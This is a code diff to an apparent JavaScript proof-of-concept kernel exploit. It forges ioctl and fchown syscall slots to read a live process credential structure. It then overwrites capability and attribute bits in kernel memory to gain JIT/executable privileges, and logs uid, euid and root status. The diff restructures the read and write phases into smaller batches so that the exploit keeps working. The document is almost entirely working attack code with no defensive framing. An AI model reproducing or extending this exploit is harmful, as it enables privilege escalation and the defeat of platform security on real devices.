@@ -391,6 +391,7 @@ function poc_prepare() {
   q.jitC1HiBack = -1; q.jitA80Back = -1; q.jitLeakOk = false; q.jitBitsOk = false; q.jitSame = false;
   q.jitW1Ret = -1; q.jitW2Ret = -1; q.jitCal = -2; q.jitRet = -2; q.jitErr = -1; q.jitOk = false;
   q.jxStep = ''; q.jxExecFd = -1; q.jxWriteFd = -1; q.jxRxAddr = 0; q.jxRwAddr = 0; q.jxWrote = false; q.jxEax = 0; q.jxOk = false;
+  q.jrStep = 'a'; q.jrRdA = [-1, -1, -1, -1]; q.jwStep = 'w1';
   p722 = q;
   globalThis.PROBE_OUTPUTS = [];
   p722Sync('P722#', `rounds=${P722_ROUNDS}|pages=${P722_PAGES}|dups=${P722_TOTAL_DUPS}|pre=${P722_PRE_TOTAL}|post=${P722_POST_TOTAL}|fakeOff=0x${P722_FAKE_OFF.toString(16)}`);
@@ -905,53 +906,100 @@ function poc_run() {
       calls.push(p722S(54, [q.hitFd + 36, 0x4004a101, q.jitOut + 0x00], 'jcLo'));
       calls.push(p722S(54, [q.hitFd + 37, 0x4004a101, q.jitOut + 0x04], 'jcHi'));
     } else if (q.phase === 'jit_read') {
-      try {
-        const cur = read_buffer(q.srcBuf, P722_SZ);
-        const np = new Uint8Array(P722_SZ); np.set(cur, 0);
-        const lc = q.liveCred;
-        p722PutU64(np, q.slotOffs[7], BigInt.asUintN(64, lc + 0x68n - 0xbcn));
-        p722PutU64(np, q.slotOffs[8], BigInt.asUintN(64, lc + 0x6cn - 0xbcn));
-        p722PutU64(np, q.slotOffs[9], BigInt.asUintN(64, lc + 0x80n - 0xbcn));
-        p722PutU64(np, q.slotOffs[17], BigInt.asUintN(64, lc + 0x84n - 0xbcn));
-        p722PutU64(np, q.slotOffs[18], BigInt.asUintN(64, lc + 0x88n - 0xbcn));
-        write_buffer(q.srcBuf, np);
-      } catch (e) {}
-      p722PushSrc(q, calls, q.srcBuf, 'jr');
-      calls.push(p722S(4, [q.sv0, q.pm4W24, 0x1c], 'jrCmdW'));
-      calls.push(p722S(3, [q.sv1, P722_CMD, 0x1c], 'jrCmdR'));
-      calls.push(p722S(54, [q.gcFd, P722_GC_SUBMIT, q.submitBufW], 'jrSubmit'));
-      calls.push(p722S(240, [q.sleep50, 0], 'jrSleep'));
-      calls.push(p722S(54, [q.hitFd + 7, 0x4004a101, q.jitOut + 0x08], 'jrC1Lo'));
-      calls.push(p722S(54, [q.hitFd + 8, 0x4004a101, q.jitOut + 0x0c], 'jrC1Hi'));
-      calls.push(p722S(54, [q.hitFd + 9, 0x4004a101, q.jitOut + 0x10], 'jrA80'));
-      calls.push(p722S(54, [q.hitFd + 17, 0x4004a101, q.jitOut + 0x14], 'jrA84'));
-      calls.push(p722S(54, [q.hitFd + 18, 0x4004a101, q.jitOut + 0x18], 'jrA88'));
+      // Post-remap the ONLY live forged read slots are 36-39 (ioctl 0x4004a101), re-forged by this
+      // phase's own submit (slots 7/8/9/17/18 go stale after R15 -> ENOTTY). Read the 5 cred dwords
+      // in two forge+read sub-batches (max 4 read slots per submit), modeled on read_copypte.
+      const lc = q.liveCred;
+      if (q.jrStep === 'a') {
+        try {
+          const cur = read_buffer(q.srcBuf, P722_SZ);
+          const np = new Uint8Array(P722_SZ); np.set(cur, 0);
+          p722PutU64(np, q.slotOffs[36], BigInt.asUintN(64, lc + 0x68n - 0xbcn));
+          p722PutU64(np, q.slotOffs[37], BigInt.asUintN(64, lc + 0x6cn - 0xbcn));
+          p722PutU64(np, q.slotOffs[38], BigInt.asUintN(64, lc + 0x80n - 0xbcn));
+          p722PutU64(np, q.slotOffs[39], BigInt.asUintN(64, lc + 0x84n - 0xbcn));
+          write_buffer(q.srcBuf, np);
+        } catch (e) {}
+        p722PushSrc(q, calls, q.srcBuf, 'jr');
+        calls.push(p722S(4, [q.sv0, q.pm4W24, 0x1c], 'jrCmdW'));
+        calls.push(p722S(3, [q.sv1, P722_CMD, 0x1c], 'jrCmdR'));
+        calls.push(p722S(54, [q.gcFd, P722_GC_SUBMIT, q.submitBufW], 'jrSubmit'));
+        calls.push(p722S(240, [q.sleep50, 0], 'jrSleep'));
+        calls.push(p722S(54, [q.hitFd + 36, 0x4004a101, q.jitOut + 0x08], 'jrC1Lo'));
+        calls.push(p722S(54, [q.hitFd + 37, 0x4004a101, q.jitOut + 0x0c], 'jrC1Hi'));
+        calls.push(p722S(54, [q.hitFd + 38, 0x4004a101, q.jitOut + 0x10], 'jrA80'));
+        calls.push(p722S(54, [q.hitFd + 39, 0x4004a101, q.jitOut + 0x14], 'jrA84'));
+      } else {
+        try {
+          const cur = read_buffer(q.srcBuf, P722_SZ);
+          const np = new Uint8Array(P722_SZ); np.set(cur, 0);
+          p722PutU64(np, q.slotOffs[36], BigInt.asUintN(64, lc + 0x88n - 0xbcn));
+          write_buffer(q.srcBuf, np);
+        } catch (e) {}
+        p722PushSrc(q, calls, q.srcBuf, 'jr');
+        calls.push(p722S(4, [q.sv0, q.pm4W24, 0x1c], 'jrCmdW'));
+        calls.push(p722S(3, [q.sv1, P722_CMD, 0x1c], 'jrCmdR'));
+        calls.push(p722S(54, [q.gcFd, P722_GC_SUBMIT, q.submitBufW], 'jrSubmit'));
+        calls.push(p722S(240, [q.sleep50, 0], 'jrSleep'));
+        calls.push(p722S(54, [q.hitFd + 36, 0x4004a101, q.jitOut + 0x18], 'jrA88'));
+      }
     } else if (q.phase === 'jit_write') {
-      try {
-        const cur = read_buffer(q.srcBuf, P722_SZ);
-        const np = new Uint8Array(P722_SZ); np.set(cur, 0);
-        const lc = q.liveCred;
-        p722PutU64(np, q.slotOffs[20], BigInt.asUintN(64, lc + 0x68n - 0x14n));
-        p722PutU64(np, q.slotOffs[21], BigInt.asUintN(64, lc + 0x82n - 0x14n));
-        write_buffer(q.srcBuf, np);
-      } catch (e) {}
-      p722PushSrc(q, calls, q.srcBuf, 'jw');
-      calls.push(p722S(4, [q.sv0, q.pm4W24, 0x1c], 'jwCmdW'));
-      calls.push(p722S(3, [q.sv1, P722_CMD, 0x1c], 'jwCmdR'));
-      calls.push(p722S(54, [q.gcFd, P722_GC_SUBMIT, q.submitBufW], 'jwSubmit'));
-      calls.push(p722S(240, [q.sleep50, 0], 'jwSleep'));
-      const jwC1Lo = q.jitC1Lo >>> 0;
-      const jwC1Hi = ((q.jitC1Hi >>> 0) | 0x60000000) >>> 0;
-      const jwA82 = ((((q.jitA80 >>> 0) >>> 16) | (((q.jitA84 >>> 0) & 0xffff) << 16)) | 0x80) >>> 0;
-      const jwA86 = (((q.jitA84 >>> 0) >>> 16) | (((q.jitA88 >>> 0) & 0xffff) << 16)) >>> 0;
-      calls.push(p722S(123, [q.hitFd + 20, jwC1Lo, jwC1Hi], 'jwW1'));
-      calls.push(p722S(123, [q.hitFd + 21, jwA82, jwA86], 'jwW2'));
-      calls.push(p722S(54, [q.hitFd + 8, 0x4004a101, q.jitOut + 0x20], 'jwRbHi'));
-      calls.push(p722S(54, [q.hitFd + 9, 0x4004a101, q.jitOut + 0x24], 'jwRbA80'));
-      calls.push(p722S(54, [q.hitFd + 36, 0x4004a101, q.jitOut + 0x28], 'jwRbPcLo'));
-      calls.push(p722S(54, [q.hitFd + 37, 0x4004a101, q.jitOut + 0x2c], 'jwRbPcHi'));
-      calls.push(p722S(6, [-1], 'jwCal'));
-      calls.push(p722S(533, [0, 0x4000, 7], 'jwJit'));
+      // Post-remap the ONLY live forged write slot is 40 (syscall 123 fchown), re-forged by this
+      // phase's own submit (slots 20/21 go stale after R15 -> ENOTTY). One fchown target per submit:
+      // w1 writes caps1 (cred+0x68), w2 writes the attr qword (cred+0x82), rb reads back via 36-39.
+      const lc = q.liveCred;
+      if (q.jwStep === 'w1') {
+        try {
+          const cur = read_buffer(q.srcBuf, P722_SZ);
+          const np = new Uint8Array(P722_SZ); np.set(cur, 0);
+          p722PutU64(np, q.slotOffs[40], BigInt.asUintN(64, lc + 0x68n - 0x14n));
+          write_buffer(q.srcBuf, np);
+        } catch (e) {}
+        p722PushSrc(q, calls, q.srcBuf, 'jw');
+        calls.push(p722S(4, [q.sv0, q.pm4W24, 0x1c], 'jwCmdW'));
+        calls.push(p722S(3, [q.sv1, P722_CMD, 0x1c], 'jwCmdR'));
+        calls.push(p722S(54, [q.gcFd, P722_GC_SUBMIT, q.submitBufW], 'jwSubmit'));
+        calls.push(p722S(240, [q.sleep50, 0], 'jwSleep'));
+        const jwC1Lo = q.jitC1Lo >>> 0;
+        const jwC1Hi = ((q.jitC1Hi >>> 0) | 0x60000000) >>> 0;
+        calls.push(p722S(123, [q.hitFd + 40, jwC1Lo, jwC1Hi], 'jwW1'));
+      } else if (q.jwStep === 'w2') {
+        try {
+          const cur = read_buffer(q.srcBuf, P722_SZ);
+          const np = new Uint8Array(P722_SZ); np.set(cur, 0);
+          p722PutU64(np, q.slotOffs[40], BigInt.asUintN(64, lc + 0x82n - 0x14n));
+          write_buffer(q.srcBuf, np);
+        } catch (e) {}
+        p722PushSrc(q, calls, q.srcBuf, 'jw');
+        calls.push(p722S(4, [q.sv0, q.pm4W24, 0x1c], 'jwCmdW'));
+        calls.push(p722S(3, [q.sv1, P722_CMD, 0x1c], 'jwCmdR'));
+        calls.push(p722S(54, [q.gcFd, P722_GC_SUBMIT, q.submitBufW], 'jwSubmit'));
+        calls.push(p722S(240, [q.sleep50, 0], 'jwSleep'));
+        const jwA82 = ((((q.jitA80 >>> 0) >>> 16) | (((q.jitA84 >>> 0) & 0xffff) << 16)) | 0x80) >>> 0;
+        const jwA86 = (((q.jitA84 >>> 0) >>> 16) | (((q.jitA88 >>> 0) & 0xffff) << 16)) >>> 0;
+        calls.push(p722S(123, [q.hitFd + 40, jwA82, jwA86], 'jwW2'));
+      } else {
+        try {
+          const cur = read_buffer(q.srcBuf, P722_SZ);
+          const np = new Uint8Array(P722_SZ); np.set(cur, 0);
+          p722PutU64(np, q.slotOffs[36], BigInt.asUintN(64, lc + 0x6cn - 0xbcn));
+          p722PutU64(np, q.slotOffs[37], BigInt.asUintN(64, lc + 0x80n - 0xbcn));
+          p722PutU64(np, q.slotOffs[38], BigInt.asUintN(64, q.curProc + 0x40n - 0xbcn));
+          p722PutU64(np, q.slotOffs[39], BigInt.asUintN(64, q.curProc + 0x44n - 0xbcn));
+          write_buffer(q.srcBuf, np);
+        } catch (e) {}
+        p722PushSrc(q, calls, q.srcBuf, 'jw');
+        calls.push(p722S(4, [q.sv0, q.pm4W24, 0x1c], 'jwCmdW'));
+        calls.push(p722S(3, [q.sv1, P722_CMD, 0x1c], 'jwCmdR'));
+        calls.push(p722S(54, [q.gcFd, P722_GC_SUBMIT, q.submitBufW], 'jwSubmit'));
+        calls.push(p722S(240, [q.sleep50, 0], 'jwSleep'));
+        calls.push(p722S(54, [q.hitFd + 36, 0x4004a101, q.jitOut + 0x20], 'jwRbHi'));
+        calls.push(p722S(54, [q.hitFd + 37, 0x4004a101, q.jitOut + 0x24], 'jwRbA80'));
+        calls.push(p722S(54, [q.hitFd + 38, 0x4004a101, q.jitOut + 0x28], 'jwRbPcLo'));
+        calls.push(p722S(54, [q.hitFd + 39, 0x4004a101, q.jitOut + 0x2c], 'jwRbPcHi'));
+        calls.push(p722S(6, [-1], 'jwCal'));
+        calls.push(p722S(533, [0, 0x4000, 7], 'jwJit'));
+      }
     } else if (q.phase === 'jit_exec') {
       if (q.jxStep === 'create') {
         calls.push(p722S(533, [0, P722_SZ, 7], 'jxCreate'));
@@ -1648,7 +1696,7 @@ function poc_done() {
         p722Sync('P722R', `alias=${q.dmapAlias.toString(16)}|restore=${rs},${rw},${rs2},${rr},${rcw},${rcr},${rsub},${rslp}|restoreOk=${restoreOk ? 1 : 0}|uidR=${uidR}|euidR=${euidR}|gidR=${gidR}|egidR=${egidR}|rootFinal=${q.dbgRootFinal ? 1 : 0}|err=${err}`);
       }
       if (ph === 'verify' && q.verifyOk && !q.jitDone && q.credOk && q.hitFd >= 0 && q.twentyTwo && q.curProc !== 0n && q.vmspace !== 0n) {
-        q.jxStep = ''; q.phase = q.liveCredOk ? 'jit_read' : 'jit_cred';
+        q.jxStep = ''; q.jrStep = 'a'; q.phase = q.liveCredOk ? 'jit_read' : 'jit_cred';
       } else {
         q.phase = 'cleanup';
       }
@@ -1661,24 +1709,35 @@ function poc_done() {
       const lc = (lo >= 0 && hi >= 0) ? (BigInt(lo >>> 0) | (BigInt(hi >>> 0) << 32n)) : 0n;
       q.liveCred = lc;
       q.liveCredOk = (lc >= 0xffff800000000000n && lc < 0xffffffffffffffffn && (lc & 7n) === 0n);
-      if (q.liveCredOk) { q.phase = 'jit_read'; }
+      if (q.liveCredOk) { q.phase = 'jit_read'; q.jrStep = 'a'; }
       else { q.jitDone = true; q.phase = 'cleanup'; }
       p722Sync('P722JX0', `proc=0x${q.curProc.toString(16)}|liveCred=0x${lc.toString(16)}|oldCred=0x${q.cred.toString(16)}|same=${(lc === q.cred && lc !== 0n) ? 1 : 0}|rd=${rv('jcLo')},${rv('jcHi')}|ok=${q.liveCredOk ? 1 : 0}|phase=${q.phase}|err=${err}`);
       return false;
     }
     if (ph === 'jit_read') {
       const err = p722ReadErrno(v, q);
-      let c1lo = -1, c1hi = -1, a80 = -1, a84 = -1, a88 = -1;
-      try {
-        const b = read_memory(q.jitOut + 0x08, 20, 'P722JR');
-        c1lo = p722U32(b, 0); c1hi = p722U32(b, 4); a80 = p722U32(b, 8);
-        a84 = p722U32(b, 12); a88 = p722U32(b, 16);
-      } catch (e) {}
-      q.jitC1Lo = c1lo; q.jitC1Hi = c1hi; q.jitA80 = a80; q.jitA84 = a84; q.jitA88 = a88;
-      const rds = [rv('jrC1Lo'), rv('jrC1Hi'), rv('jrA80'), rv('jrA84'), rv('jrA88')];
+      if (q.jrStep === 'a') {
+        // Sub-batch A: caps1.lo/.hi (cred+0x68/0x6c) + a80/a84 (cred+0x80/0x84) via slots 36-39.
+        let c1lo = -1, c1hi = -1, a80 = -1, a84 = -1;
+        try {
+          const b = read_memory(q.jitOut + 0x08, 16, 'P722JRA');
+          c1lo = p722U32(b, 0); c1hi = p722U32(b, 4); a80 = p722U32(b, 8); a84 = p722U32(b, 12);
+        } catch (e) {}
+        q.jitC1Lo = c1lo; q.jitC1Hi = c1hi; q.jitA80 = a80; q.jitA84 = a84;
+        q.jrRdA = [rv('jrC1Lo'), rv('jrC1Hi'), rv('jrA80'), rv('jrA84')];
+        q.jrStep = 'b';
+        p722Sync('P722JRA', `c1lo=0x${(c1lo >>> 0).toString(16)}|c1hi=0x${(c1hi >>> 0).toString(16)}|a80=0x${(a80 >>> 0).toString(16)}|a84=0x${(a84 >>> 0).toString(16)}|rd=${q.jrRdA.join(',')}|err=${err}`);
+        return false;
+      }
+      // Sub-batch B: a88 (cred+0x88) via slot 36, then the full leak verdict (rds across both batches).
+      let a88 = -1;
+      try { const b = read_memory(q.jitOut + 0x18, 4, 'P722JRB'); a88 = p722U32(b, 0); } catch (e) {}
+      q.jitA88 = a88;
+      const c1lo = q.jitC1Lo, c1hi = q.jitC1Hi, a80 = q.jitA80, a84 = q.jitA84;
+      const rds = [q.jrRdA[0], q.jrRdA[1], q.jrRdA[2], q.jrRdA[3], rv('jrA88')];
       q.jitLeakOk = (rds.every((x) => x === 0) && c1lo >= 0 && c1hi >= 0 && a80 >= 0 && a84 >= 0 && a88 >= 0);
       const b6f = (c1hi >>> 24) & 0xff, b82 = (a80 >>> 16) & 0xff;
-      if (q.jitLeakOk) { q.phase = 'jit_write'; }
+      if (q.jitLeakOk) { q.phase = 'jit_write'; q.jwStep = 'w1'; }
       else { q.jitDone = true; q.phase = 'cleanup'; }
       const hx = (x, n) => (x >>> 0).toString(16).padStart(n, '0');
       p722Sync('P722JX1', `cred=0x${q.liveCred.toString(16)}|caps1=0x${hx(c1hi, 8)}${hx(c1lo, 8)}|bit61=${(b6f & 0x20) ? 1 : 0}|bit62=${(b6f & 0x40) ? 1 : 0}|a80=0x${hx(a80, 8)}|b82=0x${hx(b82, 2)}|exec80=${(b82 & 0x80) ? 1 : 0}|rd=${rds.join(',')}|leakOk=${q.jitLeakOk ? 1 : 0}|phase=${q.phase}|err=${err}`);
@@ -1686,14 +1745,26 @@ function poc_done() {
     }
     if (ph === 'jit_write') {
       const err = p722ReadErrno(v, q);
+      if (q.jwStep === 'w1') {
+        q.jitW1Ret = rv('jwW1');
+        q.jwStep = 'w2';
+        p722Sync('P722JWA', `step=w1|w1=${q.jitW1Ret}|err=${err}`);
+        return false;
+      }
+      if (q.jwStep === 'w2') {
+        q.jitW2Ret = rv('jwW2');
+        q.jwStep = 'rb';
+        p722Sync('P722JWB', `step=w2|w2=${q.jitW2Ret}|err=${err}`);
+        return false;
+      }
       let hb = -1, ab = -1, pcLo = -1, pcHi = -1;
       try {
         const b = read_memory(q.jitOut + 0x20, 16, 'P722JW');
         hb = p722U32(b, 0); ab = p722U32(b, 4); pcLo = p722U32(b, 8); pcHi = p722U32(b, 12);
       } catch (e) {}
       q.jitC1HiBack = hb; q.jitA80Back = ab;
-      const w1 = rv('jwW1'), w2 = rv('jwW2'), cal = rv('jwCal'), jit = rv('jwJit');
-      q.jitW1Ret = w1; q.jitW2Ret = w2; q.jitCal = cal; q.jitRet = jit; q.jitErr = err;
+      const w1 = q.jitW1Ret, w2 = q.jitW2Ret, cal = rv('jwCal'), jit = rv('jwJit');
+      q.jitCal = cal; q.jitRet = jit; q.jitErr = err;
       const pc = (pcLo >= 0 && pcHi >= 0) ? (BigInt(pcLo >>> 0) | (BigInt(pcHi >>> 0) << 32n)) : 0n;
       q.jitSame = (pc === q.liveCred && pc !== 0n);
       const b6f = (hb >>> 24) & 0xff, b82 = (ab >>> 16) & 0xff;
